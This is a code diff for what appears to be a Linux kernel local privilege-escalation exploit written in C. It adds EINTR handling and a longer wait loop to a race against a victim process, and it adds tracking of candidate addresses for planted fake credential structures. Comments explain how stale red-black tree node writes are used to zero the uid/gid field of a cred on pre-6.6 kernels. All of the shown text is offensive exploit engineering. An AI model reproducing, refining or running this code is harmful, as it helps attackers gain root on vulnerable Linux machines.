@@ -174,11 +174,17 @@ static void run_target(void)
 static int wait_zombie(pid_t pid, siginfo_t *si)
 {
     struct timespec pause = {.tv_nsec = 200000};
-    for (int i = 0; i < 2000; i++)
+    for (int i = 0; i < 5000; i++)
     {
         memset(si, 0, sizeof(*si));
         if (waitid(P_PID, (id_t)pid, si, WEXITED | WNOHANG | WNOWAIT))
+        {
+            /* A signal delivered to the racer makes waitid fail with EINTR;
+             * that says nothing about the victim. */
+            if (errno == EINTR)
+                continue;
             return -1;
+        }
         if (si->si_pid == pid)
             return 0;
         nanosleep(&pause, NULL);
@@ -205,6 +211,30 @@ static void build_payload(unsigned char *buf, size_t off,
     memset(buf, 0, SOCKBUF);
     *(unsigned long long *)(buf + off + 0x00) = parent;
     *(unsigned long long *)(buf + off + 0x10) = target;
+}
+
+static void record_candidate(unsigned long long node)
+{
+    struct ptimer_state *s = ptimer_state();
+    const int cap = (int)(sizeof(s->candidates) / sizeof(s->candidates[0]));
+
+    if (s->candidate_n >= cap)
+    {
+        memmove(s->candidates, s->candidates + 1,
+                sizeof(s->candidates) - sizeof(s->candidates[0]));
+        s->candidate_n = cap - 1;
+    }
+    s->candidates[s->candidate_n++] = node;
+}
+
+int ptimer_candidates(unsigned long long *out, int max)
+{
+    struct ptimer_state *s = ptimer_state();
+    int n = s->candidate_n < max ? s->candidate_n : max;
+
+    for (int i = 0; i < n; i++)
+        out[i] = s->candidates[s->candidate_n - n + i];
+    return n;
 }
 
 /* Pre-6.6 kernels keep a 32-bit cred->usage, so uid starts at cred+4 and the
@@ -512,6 +542,10 @@ static void run_plant(unsigned long long target, int tag, int mode,
                  * the stale rb node needs.  Keep the node intact with a
                  * self-parent (RB_EMPTY_NODE stops rb_next from walking away
                  * from the page) and let W2 zero the uid/gid word afterwards. */
+                /* Remember where this fake cred would live: rb_erase may fire
+                 * the write after run_plant has given up.  Only payloads that
+                 * survived the layout checks get a slot. */
+                record_candidate(V + 0x78);
                 build_payload(payload, off, V + 0x78, target);
                 ptimer_build_cred_61(payload, off, blob, page);
                 ptimer_logf("[+] plant%d fake cred node=%#zx blob=%#zx sec=%#llx\n",
@@ -532,6 +566,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
                     res->retry = 1;
                     return;
                 }
+                record_candidate(V + 0x78);
                 build_payload(payload, off, V + 0x78, target);
                 /* c[0]=A (usage), c[1]=uid/gid will be dirtied by rb erase,
                  * c[2]=suid/sgid = target, both fixed by later zero plants. */
